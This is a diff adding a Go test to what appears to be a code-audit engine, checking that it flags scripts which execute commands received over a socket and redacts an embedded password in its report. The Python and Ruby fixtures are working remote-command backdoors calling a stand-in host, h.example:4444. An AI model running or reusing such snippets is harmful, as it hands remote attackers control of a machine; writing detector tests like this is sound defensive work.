@@ -183,6 +183,22 @@ func TestScriptPasswordIsHidden(t *testing.T) {
 	}
 }
 
+// Code that runs what a connection sends is refused with the name of the call.
+func TestCodePasswordIsHidden(t *testing.T) {
+	e := auditEngine(t)
+	for name, code := range map[string]string{
+		"a.py": "import socket, os\ns = socket.socket()\ns.connect((\"h.example\", 4444))\nc = s.recv(1024).decode()\nos.system(c + ' | mysql -u root -pHunter2')\n",
+		"a.rb": "require 'socket'\ns = TCPSocket.new('h.example', 4444)\nl = s.gets\nsystem(l + ' | curl -u deploy:Hunter2 h.ex')\n",
+	} {
+		r := runScript(t, e, name, code)
+		if len(r.Hits) == 0 || len(r.Hits[0].Found) == 0 || r.Hits[0].RuleID != BashReverseShell {
+			t.Errorf("%s: %+v", name, r.Hits)
+		} else if s := r.Hits[0].Found[0].Text; strings.Contains(s, "Hunter") || !strings.Contains(s, "system(...)") {
+			t.Errorf("%s shows %q", name, s)
+		}
+	}
+}
+
 func TestScriptPrivateKeyInProject(t *testing.T) {
 	e := auditEngine(t)
 	for name, texts := range map[string][]string{
